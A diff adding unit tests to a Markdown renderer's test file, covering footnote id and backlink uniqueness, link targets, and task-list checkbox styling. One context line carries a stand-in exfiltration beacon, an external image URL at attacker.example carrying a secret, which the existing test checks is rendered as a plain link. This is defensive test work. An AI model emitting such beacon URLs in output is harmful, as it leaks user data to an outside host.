@@ -47,6 +47,34 @@ test("the report outline can use real headings without splitting the Markdown do
   assert.doesNotMatch(render(text), /<h[1-4]>/);
 });
 
+test("footnotes and return links stay in the same Markdown block and tab", () => {
+  const text = "Note[^1] again[^1]. [More](https://example.com/)\n\n[^1]: Details.";
+  const html = renderToStaticMarkup(
+    createElement(
+      "main",
+      null,
+      createElement(md.Markdown, { text }),
+      createElement(md.Markdown, { text, semanticHeadings: true }),
+    ),
+  );
+  const ids = [...html.matchAll(/ id="([^"]+)"/g)].map((match) => match[1]);
+  assert.equal(new Set(ids).size, ids.length);
+  const blocks = html.match(/<p [^>]*>Note[\s\S]*?<\/section>/g);
+  assert.equal(blocks?.length, 2);
+  for (const block of blocks) {
+    const links = block.match(/<a [^>]*data-footnote-(?:ref|backref)[^>]*>/g);
+    assert.equal(links?.length, 4);
+    for (const link of links) {
+      assert.doesNotMatch(link, /target="_blank"/);
+      const target = link.match(/href="#([^"]+)"/)[1];
+      assert.ok(block.includes(` id="${target}"`));
+    }
+    const label = block.match(/aria-describedby="([^"]+)"/)[1];
+    assert.ok(block.includes(` id="${label}"`));
+    assert.match(block, /<a [^>]*target="_blank"[^>]*href="https:\/\/example\.com\/"/);
+  }
+});
+
 test("an external image renders as a link with its alt text and URL, not an <img>", () => {
   const url = "https://attacker.example/leak?data=SECRET";
   const html = render(`see ![beacon](${url})`);
@@ -151,4 +179,18 @@ test("untagged and indented code blocks render as block code instead of inline c
     inline,
     /<p [^>]*>Run <code class="break-all rounded bg-muted px-1 py-0\.5 font-mono text-\[0\.85em\]">curl -i<\/code> on the host<\/p>/,
   );
+});
+
+test("a GFM checkbox keeps the list styles for numbered steps and ordinary bullets", () => {
+  const ordered = render("4. [x] Draft\n5. Review");
+  assert.match(ordered, /<ol [^>]*class="[^"]*list-decimal[^"]*"/);
+  assert.match(ordered, /<ol [^>]*start="4"/);
+  assert.match(ordered, /<input type="checkbox" [^>]*checked=""/);
+
+  const unordered = render("- [ ] Draft\n- Review");
+  assert.match(unordered, /<ul [^>]*class="[^"]*list-disc[^"]*"/);
+  assert.match(unordered, /<ul [^>]*class="[^"]*contains-task-list[^"]*"/);
+  assert.match(unordered, /\.task-list-item\]:list-none/);
+  assert.match(unordered, /<li class="task-list-item"><input type="checkbox"/);
+  assert.match(unordered, /<li>Review<\/li>/);
 });
